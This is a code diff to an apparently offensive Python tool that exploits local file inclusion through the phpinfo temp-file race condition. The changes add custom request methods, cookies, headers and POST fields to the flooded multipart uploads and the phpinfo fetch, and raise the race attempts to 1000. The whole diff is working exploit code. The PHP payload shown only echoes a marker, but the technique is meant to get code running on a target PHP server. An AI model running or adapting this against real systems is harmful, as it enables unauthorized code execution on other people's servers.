@@ -31,7 +31,7 @@ class RaceConditionTechnique(BaseTechnique):
     DUMMY_FILES = 20
     DUMMY_SIZE = 100
     HEADER_PADDING = 4000
-    MAX_ATTEMPTS = 200
+    MAX_ATTEMPTS = 1000
     LFI_THREADS = 5
     EXTRA_HEADERS = 0
     RACE_CONCURRENCY = 20
@@ -75,8 +75,11 @@ class RaceConditionTechnique(BaseTechnique):
         php_code = f'<?php echo "{marker}"; ?>'
 
         parsed = ParsedURL(cfg.phpinfo)
+        raw = cfg.phpinfo_req
+        extra_post = raw.get('data', '') if raw else ''
         boundary = f'BTteaLFI{random_string()}'
-        body = self._build_phpinfo_multipart(boundary, php_code)
+        body = self._build_phpinfo_multipart(
+            boundary, php_code, extra_post)
         body_bytes = body.encode()
 
         uri = parsed.uri
@@ -86,10 +89,19 @@ class RaceConditionTechnique(BaseTechnique):
         pad = 'A' * self.HEADER_PADDING
 
         cookie_line = f'PHPSESSID=bttealfi; pad={pad}'
-        if cfg.target.cookie:
+        if raw and raw.get('cookie'):
+            cookie_line = f'{raw["cookie"]}; {cookie_line}'
+        elif cfg.target.cookie:
             cookie_line = f'{cfg.target.cookie}; {cookie_line}'
 
         extra_hdrs = ''
+        if raw:
+            for k, v in raw.get('headers', {}).items():
+                lk = k.lower()
+                if lk in ('content-type', 'content-length',
+                           'host', 'cookie', 'connection'):
+                    continue
+                extra_hdrs += f"{k}: {v}\r\n"
         for i in range(self.EXTRA_HEADERS):
             extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
 
@@ -468,16 +480,37 @@ class RaceConditionTechnique(BaseTechnique):
     # ------------------------------------------------------------------
     def _fetch_phpinfo(self):
         parsed = ParsedURL(self.config.phpinfo)
-        uri = parsed.uri
-        if parsed.query:
-            uri += '?' + parsed.query
+        raw = self.config.phpinfo_req
 
-        req = (
-            f"GET {uri} HTTP/1.1\r\n"
-            f"Host: {parsed.netloc}\r\n"
-            f"Connection: close\r\n"
-            f"\r\n"
-        )
+        if raw:
+            method = raw['method']
+            uri = parsed.uri
+            if parsed.query:
+                uri += '?' + parsed.query
+            hdrs = f"{method} {uri} HTTP/1.1\r\n"
+            hdrs += f"Host: {parsed.netloc}\r\n"
+            if raw.get('cookie'):
+                hdrs += f"Cookie: {raw['cookie']}\r\n"
+            for k, v in raw.get('headers', {}).items():
+                hdrs += f"{k}: {v}\r\n"
+            body = raw.get('data', '')
+            if body:
+                hdrs += f"Content-Length: {len(body.encode())}\r\n"
+                if 'Content-Type' not in raw.get('headers', {}):
+                    hdrs += ("Content-Type: application/x-www-form-"
+                             "urlencoded\r\n")
+            hdrs += "Connection: close\r\n\r\n"
+            req = hdrs + body
+        else:
+            uri = parsed.uri
+            if parsed.query:
+                uri += '?' + parsed.query
+            req = (
+                f"GET {uri} HTTP/1.1\r\n"
+                f"Host: {parsed.netloc}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            )
         try:
             conn = socket.create_connection(
                 (parsed.domain, parsed.port),
@@ -554,7 +587,8 @@ class RaceConditionTechnique(BaseTechnique):
 
         return None
 
-    def _build_phpinfo_multipart(self, boundary, php_code):
+    def _build_phpinfo_multipart(self, boundary, php_code,
+                                  extra_post_data=''):
         """Build multipart body for the phpinfo upload.
 
         The target PHP file is placed FIRST so its ``$_FILES`` entry
@@ -562,8 +596,25 @@ class RaceConditionTechnique(BaseTechnique):
         Many dummy file uploads follow — phpinfo has to render every
         ``$_FILES`` entry, which keeps the script executing (and the
         temp file alive) while we race to include it.
+
+        If ``extra_post_data`` is given (URL-encoded form body from
+        ``--phpinfo-req``), those fields are included as multipart
+        form fields so the phpinfo page receives the POST parameters
+        it needs to trigger.
         """
         parts = []
+
+        if extra_post_data:
+            from urllib.parse import parse_qsl
+            for name, value in parse_qsl(extra_post_data,
+                                          keep_blank_values=True):
+                parts.append(
+                    f'--{boundary}\r\n'
+                    f'Content-Disposition: form-data; '
+                    f'name="{name}"\r\n'
+                    f'\r\n'
+                    f'{value}\r\n'
+                )
 
         # Target file — appears first in $_FILES output
         parts.append(
